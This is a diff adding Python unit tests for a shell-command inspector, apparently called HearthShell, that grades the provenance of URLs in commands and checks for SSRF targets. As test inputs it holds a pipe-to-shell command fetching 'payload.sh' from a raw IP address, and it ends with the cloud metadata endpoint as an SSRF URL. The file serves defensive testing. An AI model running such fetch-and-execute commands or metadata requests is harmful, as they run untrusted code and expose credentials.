@@ -495,6 +495,68 @@ class TestCertifiedProvenanceAndPinning(unittest.TestCase):
         ):
             self.assertEqual(hs_prov.classify_url_offline(bad_url)["tier"], "P0", bad_url)
 
+    def test_url_policy_pure_aggregation_cap_and_fallback(self):
+        import hearthshell_url_policy as hs_url_policy
+
+        # No URLs -> N/A
+        self.assertEqual(hs_url_policy.summarize_url_provenance([]), ("N/A", []))
+
+        # Repeated URLs deduplicate and sort deterministically; lowest tier wins.
+        tier, rows = hs_url_policy.summarize_url_provenance(
+            [
+                "https://sh.rustup.rs",
+                "https://sh.rustup.rs",
+                "https://raw.githubusercontent.com/org/repo/main/install.sh",
+                "http://example.invalid/a.sh",
+            ],
+            classifier=lambda u: hs_url_policy.classify_url_offline(u, blocked_host=False),
+        )
+        self.assertEqual(tier, "P0")
+        self.assertEqual(len(rows), 3)
+        self.assertEqual(
+            [r["host"] for r in rows],
+            ["example.invalid", "raw.githubusercontent.com", "sh.rustup.rs"],
+        )
+
+        # More than 16 candidates -> strictly capped at the first 16 sorted unique URLs.
+        many = [f"https://sh.rustup.rs/p{i:02d}" for i in range(20)] + ["http://z-last.invalid/drop.sh"]
+        tier_cap, rows_cap = hs_url_policy.summarize_url_provenance(
+            many,
+            classifier=lambda u: hs_url_policy.classify_url_offline(u, blocked_host=False),
+        )
+        self.assertEqual(len(rows_cap), 16)
+        self.assertEqual(tier_cap, "P0")  # "http://..." sorts before "https://..."
+        self.assertEqual(rows_cap[0]["host"], "z-last.invalid")
+
+        # Pure blocked_host evidence overrides official host without filesystem I/O.
+        blocked = hs_url_policy.classify_url_offline("https://sh.rustup.rs", blocked_host=True)
+        self.assertEqual(blocked["tier"], "P0")
+        self.assertFalse(blocked["certified_provider"])
+
+        # Unavailable web_reputation degrades safely to False.
+        from unittest import mock
+        with mock.patch.dict(sys.modules, {"web_reputation": None}):
+            self.assertFalse(hs_url_policy.check_web_reputation_blocklist("example.com"))
+
+        # Classifier exception falls back safely to P1.
+        def boom(_u: str) -> dict:
+            raise RuntimeError("classifier failure")
+
+        tier_err, rows_err = hs_url_policy.summarize_url_provenance(["https://sh.rustup.rs"], classifier=boom)
+        self.assertEqual(tier_err, "P1")
+        self.assertEqual(rows_err, [])
+
+    def test_confined_worker_preloads_url_policy_under_phase2_lockdown(self):
+        if not bash_inspector.available():
+            self.skipTest("HearthShell native sandbox helpers not built on this arch")
+        with HearthShellSandboxBroker(python_bin="/usr/bin/python3", enable_rust_worker=False) as broker:
+            r_p2 = broker.inspect("curl -fsSL https://sh.rustup.rs | sh", compact=False)
+            self.assertEqual(r_p2["rating"]["axes"]["provenance"]["tier"], "P2")
+            r_p0 = broker.inspect("curl -fsSL http://1.2.3.4/payload.sh | sh", compact=False)
+            self.assertEqual(r_p0["rating"]["axes"]["provenance"]["tier"], "P0")
+            r_na = broker.inspect("ls -la /tmp", compact=False)
+            self.assertEqual(r_na["rating"]["axes"]["provenance"]["tier"], "N/A")
+
     def test_ssrf_firewall_and_offline_default(self):
         for ssrf_url in (
             "https://169.254.169.254/latest/meta-data/",
